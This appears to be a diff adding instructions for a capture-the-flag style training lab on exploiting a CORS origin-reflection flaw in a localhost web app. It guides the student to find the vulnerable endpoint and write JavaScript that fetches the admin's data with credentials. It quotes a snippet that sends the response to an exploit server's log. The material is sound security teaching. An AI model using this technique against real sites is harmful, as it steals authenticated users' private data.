@@ -1,0 +1,43 @@
+Activity-1: Basic Origin Reflection
+
+
+Objective: Exploit flawed implementation of CORS to retrieve sensitive information
+
+Credentials for testing: "Laksh:SecretPwd!"
+
+Problem Statement:
+
+
+
+In attacks involving CORS, there are three entities. One is the attacker website and another is victim website, and the last is ofcourse the end-user (browser) which facilitates the attack by clicking something in the attackers website. Wrt end-user, there is you as an end-user who is donning the hat of the attacker to figure out how to launch the attack by interacting with the victim website to figure out payload to use on the attacker website. But the main end-user is an admin (victim end-user) who will click something on the attacker website (the payload you launched). 
+
+When you attempt this activity, the cLab app will start a container with a web application running at http://localhost:30000. This is the victim website. You (attacker end-user) can access the site via your web browser. Use Login credentials: "Laksh:SecretPwd!". To mimic the admin end-user visiting an attacker website, we also provide an exploit-Server hosted at http://localhost:30001, where you need to specify the payload. The deliver to victim button mimics the admin user visiting the attacker website containing the payload.
+
+
+
+The victim website has an insecure CORS configuration in that it trusts all origins and just reflects the same origin in the response. Look at guidance that explains the setup in more detail. To solve the lab, craft JavaScript code that uses CORS to contact the right api endpoint to get some sensitive information and then dumps the response (which contains admin userid etc) to the attacker website console (which is nothing but the exploit-server console), whose logs you can access via "http://localhost:30001/log". The lab is solved when you successfully log the response to the log file, you will get a flag.
+
+
+
+
+
+Guidance:
+
+
+
+Your first task is to explore how the user-id is being fetched. Use firefox developer tools (network tab for this). For each request, check the response as well (you can also select raw to see the raw html code). You will notice that there is a specific call being made to a specific api-end point to get user id.
+Once you identify the end-point, you need to check its CORS capability. Since you are within the same domain as the endpoint, browsers will not add origin header. You have to mimic what happens if this request was launched from another origin (i.e. attacker website). So, for this, you can edit the header being sent.
+Select the specific request which is fetching the userid
+Right click and select edit and resend
+Here add a new header called origin and in value, type any random URL (different origin from localhost:30000)
+See the request and response header for this resend request. Use raw for better clarity. Notice the use of CORS fields. This should tell you what vulnerability the end-point has.
+Based on the above, craft an exploit involving javascript to contact this end point and then dump the resulting response to the log endpoint of the exploit server (something along the lines of location='/log?key='+this.responseText;). Be sure to include credentials in the request.
+In the exploit server, you are specifying a payload. Post this, we will mimic an admin user accessing this payload.
+The results of the payload should be such that the admin user will contact the vulnerable end-point with admin credentials (cookies etc) and once response comes, the payload will read the response and dump it to log endpoint of the exploit server.
+If you do this successfully, you should see a flag in the log.
+Note: if CORS were configured properly, when the admin user contacts the end point, the resulting response will not be allowed to be accessed by the attacker website code. Because of the vulnerability you are able to access.
+
+
+Submission:
+
+Submit the flag you found in the logs via "/home/labDirectory/flag.txt". Also submit your exact exploit in "/home/labDirectory/exploit.txt"
